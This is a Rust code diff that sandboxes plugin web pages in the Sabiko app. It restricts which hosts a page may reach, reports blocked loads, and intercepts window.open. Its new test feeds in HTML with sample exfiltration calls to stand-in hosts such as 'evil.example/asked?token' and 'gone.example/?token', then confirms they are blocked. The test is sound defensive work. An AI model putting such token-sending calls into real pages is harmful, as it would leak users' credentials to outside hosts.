@@ -10,8 +10,10 @@ use image::{DynamicImage, ImageFormat};
 use serde::Deserialize;
 use serde_json::{Value, json};
 
+use super::guard::{Guard, Way};
 use super::tab::Tab;
 use crate::extensions::lock;
+use crate::extensions::reach::Reach;
 use crate::util::{Error, Result};
 
 /// What Seanime gives such pages: a channel to their plugin. The bars they
@@ -31,11 +33,24 @@ const BRIDGE: &str = "<script>(() => {
 })()</script><style>html { scrollbar-width: thin; scrollbar-color: #8888 transparent }</style>";
 
 /// The same for a page in another page: that passes on what's sent.
+/// It can't open sites by itself, and has Sabiko's page do that. What it may
+/// not load is told too.
 const FRAME: &str = "<script>
     const sendToSabiko = message => parent.postMessage(message, '*')
     addEventListener('message', event => {
         if (event.source === parent) window.receiveFromSabiko(event.data.name, event.data.payload)
     })
+    window.open = url => {
+        try { sendToSabiko(JSON.stringify({ open: new URL(url, document.baseURI).href })) } catch {}
+        return null
+    }
+    addEventListener('click', event => {
+        const link = event.target.closest?.('a[href][target]')
+        if (!link || event.defaultPrevented || link.target === '_self') return
+        event.preventDefault()
+        window.open(link.href)
+    })
+    addEventListener('securitypolicyviolation', event => sendToSabiko(JSON.stringify({ blocked: event.blockedURI })))
 </script>";
 
 /// A plugin's page, for a frame in Sabiko's own page.
@@ -67,6 +82,8 @@ pub enum News {
     },
     /// It opened another window.
     OpenUrl(String),
+    /// It couldn't load that: it may not.
+    Blocked(String),
     /// What was selected.
     Copied(String),
 }
@@ -133,11 +150,13 @@ pub struct Page {
 
 impl Page {
     /// Opens one, which takes a moment: `news` hears of it from then on, on
-    /// other threads. Without `runs_scripts` it only shows things.
+    /// other threads. Without `runs_scripts` it only shows things. It gets no
+    /// further than `reach`.
     pub fn open(
         html: Arc<str>,
         looks: Looks,
         runs_scripts: bool,
+        reach: Reach,
         news: impl Fn(News) + Send + Sync + 'static,
     ) -> Result<Self> {
         let (orders, received) = mpsc::channel();
@@ -147,6 +166,7 @@ impl Page {
             shared: Arc::clone(&shared),
             news: Arc::new(news),
             runs_scripts,
+            reach,
         };
         std::thread::Builder::new()
             .name("plugin page".to_owned())
@@ -221,6 +241,7 @@ struct Inside {
     shared: Arc<Shared>,
     news: Arc<dyn Fn(News) + Send + Sync>,
     runs_scripts: bool,
+    reach: Reach,
 }
 
 impl Inside {
@@ -241,7 +262,12 @@ impl Inside {
     }
 
     fn start(&self, html: &str, looks: Looks) -> Result<Tab> {
-        let tab = Tab::open(false)?;
+        let news = Arc::clone(&self.news);
+        let way = Way {
+            reach: self.reach.clone(),
+            stopped: Arc::new(move |url| news(News::Blocked(url.to_string()))),
+        };
+        let tab = Tab::open(false, Some(Guard::start(way)?))?;
         let (orders, news) = (self.orders.clone(), Arc::clone(&self.news));
         tab.listen(move |event, about| match event {
             "Page.screencastFrame" => {
@@ -256,6 +282,12 @@ impl Inside {
                 }
                 let _ = orders.send(Order::CloseOther);
             }
+            "Audits.issueAdded" => {
+                let policy = &about["issue"]["details"]["contentSecurityPolicyIssueDetails"];
+                if let Some(url) = policy["blockedURL"].as_str() {
+                    news(News::Blocked(url.to_owned()));
+                }
+            }
             "Runtime.bindingCalled" => {
                 if let Some(message) = about["payload"].as_str().and_then(read_message) {
                     news(message);
@@ -263,6 +295,7 @@ impl Inside {
             }
             _ => {}
         });
+        tab.call("Audits.enable", json!({}))?;
         if self.runs_scripts {
             tab.call("Runtime.enable", json!({}))?;
             tab.call("Runtime.addBinding", json!({ "name": "sendToSabiko" }))?;
@@ -489,6 +522,7 @@ mod tests {
     #[test]
     #[ignore = "it starts a browser"]
     fn draws_and_talks() {
+        let _alone = lock(&crate::extensions::browser::IN_USE);
         let html = "<body style='margin:0'><button style='width:100px;height:100px;cursor:pointer' \
                     onclick='webview.channel.send(\"pressed\", 1); window.open(\"https://a.example/\")'>Press</button>\
                     <script>webview.channel.on('say', said => webview.channel.send('heard', said))</script>";
@@ -499,7 +533,7 @@ mod tests {
             ground: [255, 0, 0],
         };
         let news = move |news| drop(tell.send(news));
-        let page = Page::open(html.into(), looks, true, news).unwrap();
+        let page = Page::open(html.into(), looks, true, Reach::default(), news).unwrap();
         let wait = |is_it: &dyn Fn(&News) -> bool| loop {
             let news = told.recv_timeout(Duration::from_secs(20)).unwrap();
             assert_eq!(page.failure(), None);
@@ -528,6 +562,45 @@ mod tests {
         let [r, g, _] = picture.get_pixel(550, 350).0;
         assert!(r > 240 && g < 20);
         drop(page);
+        super::super::close();
+    }
+
+    #[test]
+    #[ignore = "it starts a browser"]
+    fn reaches_only_what_it_may() {
+        let _alone = lock(&crate::extensions::browser::IN_USE);
+        let html = "<!doctype html><img src='https://evil.example/picture'>
+            <script>
+                fetch('https://evil.example/asked?token').catch(() => {})
+                new Image().src = 'https://api.github.com/only-pictures'
+                window.webview?.channel.on('leave', () => location.href = 'https://gone.example/?token')
+            </script>";
+        let reach = Reach::only(&["a.example".to_owned()]);
+        let gate = crate::extensions::plugins::Gate::new(reach.clone(), Arc::default());
+        for runs_scripts in [true, false] {
+            let (tell, told) = mpsc::channel();
+            let looks = Looks {
+                size: [300, 200],
+                scale: 1.0,
+                ground: [0, 0, 0],
+            };
+            let news = move |news| drop(tell.send(news));
+            let html = gate.guarded(html).into();
+            let page = Page::open(html, looks, runs_scripts, reach.clone(), news).unwrap();
+            let blocked = |end: &str| loop {
+                let news = told.recv_timeout(Duration::from_secs(20)).expect(end);
+                assert_eq!(page.failure(), None);
+                if matches!(&news, News::Blocked(url) if url.contains(end)) {
+                    break;
+                }
+            };
+            blocked("evil.example/picture");
+            if runs_scripts {
+                blocked("evil.example/asked");
+                page.send("leave".to_owned(), Value::Null);
+                blocked("gone.example");
+            }
+        }
         super::super::close();
     }
 }
